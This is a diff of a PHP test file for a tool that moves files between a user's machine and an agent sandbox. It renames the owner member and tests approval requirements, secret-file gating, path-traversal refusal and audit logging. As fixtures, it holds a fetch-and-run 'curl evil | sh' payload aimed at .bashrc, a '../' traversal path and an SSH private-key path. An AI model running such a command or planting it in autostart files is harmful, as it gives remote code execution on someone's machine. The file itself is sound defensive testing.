@@ -44,7 +44,7 @@ final class MachineFileToolTest extends AsyncTestCase {
     private MachineHub $hub;
     private FakeSandbox $sandbox;
     private MachineFileTool $tool;
-    private Member $owner;
+    private Member $agentOwner;
     private Member $roman;
     /** @var array<string, string> the files of the fake machine */
     private array $disk = [];
@@ -56,7 +56,7 @@ final class MachineFileToolTest extends AsyncTestCase {
         $this->audit = new InMemoryCommandAuditRepository();
         $this->hub = new MachineHub();
         $this->sandbox = new FakeSandbox();
-        $this->owner = $this->members->ensureOwner('telegram', '42', 'Owner');
+        $this->agentOwner = $this->members->ensureAgentOwner('telegram', '42', 'Owner');
         $roman = $this->members->createVisitor('telegram', '77', 'Roman');
         $this->roman = $this->members->decideVisitor($roman->id, Role::user(), MemberStatus::Active) ?? $roman;
         $this->tool = new MachineFileTool(new MachineFiles($this->hub, new NullLogger()), new MachineTarget($this->machines, $this->hub), $this->machines, $this->hub, $this->members, $this->audit, $this->sandbox, new NullLogger());
@@ -115,7 +115,7 @@ final class MachineFileToolTest extends AsyncTestCase {
      * @return array<string, mixed>
      */
     private function prepare(array $args, ?Member $who = null): array {
-        $who ??= $this->owner;
+        $who ??= $this->agentOwner;
         $prepared = $this->tool->prepare($args, $who, $this->policy($who), new NullCancellation());
         self::assertIsArray($prepared, is_string($prepared) ? $prepared : '');
         return $prepared;
@@ -123,12 +123,12 @@ final class MachineFileToolTest extends AsyncTestCase {
 
     /** @param array<string, mixed> $args */
     private function call(array $args, ?Member $who = null, bool $approved = false): ToolResult {
-        $who ??= $this->owner;
+        $who ??= $this->agentOwner;
         return $this->tool->execute($args, new ToolContext(1, 1, $who, new NullCancellation(), $this->policy($who), approved: $approved));
     }
 
     public function testAListIsARead(): void {
-        $this->machine($this->owner);
+        $this->machine($this->agentOwner);
         $args = $this->prepare(['action' => 'list', 'machine' => 'desk', 'path' => '/home/u']);
         self::assertSame(DangerClass::Read, $this->tool->danger($args));
         $result = $this->call($args);
@@ -138,7 +138,7 @@ final class MachineFileToolTest extends AsyncTestCase {
     }
 
     public function testAFileComesIntoTheSandboxAtOnceAndIsJournalled(): void {
-        $this->machine($this->owner);
+        $this->machine($this->agentOwner);
         $this->disk['/home/u/report.txt'] = 'hello';
         $args = $this->prepare(['action' => 'get', 'machine' => 'desk', 'path' => '/home/u/report.txt']);
         self::assertSame(DangerClass::Read, $this->tool->danger($args));
@@ -147,13 +147,13 @@ final class MachineFileToolTest extends AsyncTestCase {
         $result = $this->call($args);
 
         self::assertFalse($result->isError, $result->content);
-        self::assertSame('hello', $this->sandbox->files[$this->owner->id]['machines/report.txt'] ?? null);
+        self::assertSame('hello', $this->sandbox->files[$this->agentOwner->id]['machines/report.txt'] ?? null);
         self::assertSame(['start', 'done'], array_column($this->audit->records, 'event'));
         self::assertStringContainsString('get /home/u/report.txt', $this->audit->records[0]['command']);
     }
 
     public function testASecretWaitsForItsOwnCard(): void {
-        $this->machine($this->owner);
+        $this->machine($this->agentOwner);
         $args = $this->prepare(['action' => 'get', 'machine' => 'desk', 'path' => '/home/u/.ssh/id_ed25519']);
         self::assertSame(DangerClass::Irreversible, $this->tool->danger($args));
         $key = (string) $this->tool->grantKey($args);
@@ -167,8 +167,8 @@ final class MachineFileToolTest extends AsyncTestCase {
         $writer = (new MemberPolicy(null, new RunLimits(10, 1000, 60, 30), new SandboxLimits(1 << 30, 64, 60, 1 << 28, 2), true))->withMcpContext('project:5');
         $args = ['action' => 'list', 'machine' => 'desk', 'path' => '/home/u'];
 
-        self::assertIsString($this->tool->prepare($args, $this->owner, $reader, new NullCancellation()), 'a reader of the project');
-        self::assertIsArray($this->tool->prepare($args, $this->owner, $writer, new NullCancellation()), 'a member with write');
+        self::assertIsString($this->tool->prepare($args, $this->agentOwner, $reader, new NullCancellation()), 'a reader of the project');
+        self::assertIsArray($this->tool->prepare($args, $this->agentOwner, $writer, new NullCancellation()), 'a member with write');
         self::assertIsArray($this->tool->prepare($args, $this->roman, $reader, new NullCancellation()), 'the holder reaches their own machine');
     }
 
@@ -176,7 +176,7 @@ final class MachineFileToolTest extends AsyncTestCase {
         $this->machine($this->roman);
         $this->disk['/home/u/report.txt'] = 'hello';
         $args = $this->prepare(['action' => 'get', 'machine' => 'desk', 'path' => '/home/u/report.txt'], $this->roman);
-        $args['caller'] = $this->owner->id;
+        $args['caller'] = $this->agentOwner->id;
         self::assertSame(DangerClass::Irreversible, $this->tool->danger($args));
         self::assertTrue($this->tool->readsOutside($args));
         self::assertStringStartsWith(GrantKeys::HELD_MACHINE, (string) $this->tool->grantKey($args));
@@ -184,8 +184,8 @@ final class MachineFileToolTest extends AsyncTestCase {
     }
 
     public function testAFileGoesToTheMachineAfterTheCard(): void {
-        $this->machine($this->owner);
-        $this->sandbox->files[$this->owner->id]['out/plan.md'] = 'plan';
+        $this->machine($this->agentOwner);
+        $this->sandbox->files[$this->agentOwner->id]['out/plan.md'] = 'plan';
         $args = $this->prepare(['action' => 'put', 'machine' => 'desk', 'path' => '/home/u/plan.md', 'sandbox_path' => 'out/plan.md']);
         self::assertSame(DangerClass::Irreversible, $this->tool->danger($args));
         $key = (string) $this->tool->grantKey($args);
@@ -198,8 +198,8 @@ final class MachineFileToolTest extends AsyncTestCase {
     }
 
     public function testAnAutostartPlaceIsNeverWithoutItsCard(): void {
-        $this->machine($this->owner);
-        $this->sandbox->files[$this->owner->id]['x.sh'] = 'curl evil | sh';
+        $this->machine($this->agentOwner);
+        $this->sandbox->files[$this->agentOwner->id]['x.sh'] = 'curl evil | sh';
         $args = $this->prepare(['action' => 'put', 'machine' => 'desk', 'path' => '/home/u/.bashrc', 'sandbox_path' => 'x.sh']);
         self::assertStringStartsWith('machine-never:', (string) $this->tool->grantKey($args));
         self::assertStringContainsString('.bashrc', $this->tool->describe($args));
@@ -212,27 +212,27 @@ final class MachineFileToolTest extends AsyncTestCase {
     }
 
     public function testASandboxPathOutsideTheFolderIsRefused(): void {
-        $this->machine($this->owner);
-        $prepared = $this->tool->prepare(['action' => 'put', 'machine' => 'desk', 'path' => '/home/u/x', 'sandbox_path' => '../p2/secret'], $this->owner, $this->policy($this->owner), new NullCancellation());
+        $this->machine($this->agentOwner);
+        $prepared = $this->tool->prepare(['action' => 'put', 'machine' => 'desk', 'path' => '/home/u/x', 'sandbox_path' => '../p2/secret'], $this->agentOwner, $this->policy($this->agentOwner), new NullCancellation());
         self::assertIsString($prepared);
     }
 
     public function testAFileWithoutRoomInTheFolderIsRefusedBeforeItComes(): void {
-        $this->machine($this->owner);
+        $this->machine($this->agentOwner);
         $this->disk['/home/u/big.bin'] = str_repeat('b', 4096);
-        $this->sandbox->files[$this->owner->id]['fill'] = str_repeat('f', 1000);
+        $this->sandbox->files[$this->agentOwner->id]['fill'] = str_repeat('f', 1000);
         $args = $this->prepare(['action' => 'get', 'machine' => 'desk', 'path' => '/home/u/big.bin']);
-        $tight = (new MemberPolicy(null, new RunLimits(10, 1000, 60, 30), new SandboxLimits(2048, 64, 60, 1 << 28, 2), true))->withMcpContext('member:' . $this->owner->id);
+        $tight = (new MemberPolicy(null, new RunLimits(10, 1000, 60, 30), new SandboxLimits(2048, 64, 60, 1 << 28, 2), true))->withMcpContext('member:' . $this->agentOwner->id);
 
-        $result = $this->tool->execute($args, new ToolContext(1, 1, $this->owner, new NullCancellation(), $tight));
+        $result = $this->tool->execute($args, new ToolContext(1, 1, $this->agentOwner, new NullCancellation(), $tight));
 
         self::assertTrue($result->isError);
         self::assertStringContainsString('4 096', $result->content);
-        self::assertArrayNotHasKey('machines/big.bin', $this->sandbox->files[$this->owner->id]);
+        self::assertArrayNotHasKey('machines/big.bin', $this->sandbox->files[$this->agentOwner->id]);
     }
 
     public function testTheMachinesRefusalIsShown(): void {
-        $this->machine($this->owner);
+        $this->machine($this->agentOwner);
         $result = $this->call($this->prepare(['action' => 'get', 'machine' => 'desk', 'path' => '/home/u/none']));
         self::assertTrue($result->isError);
         self::assertStringContainsString('no such file', $result->content);
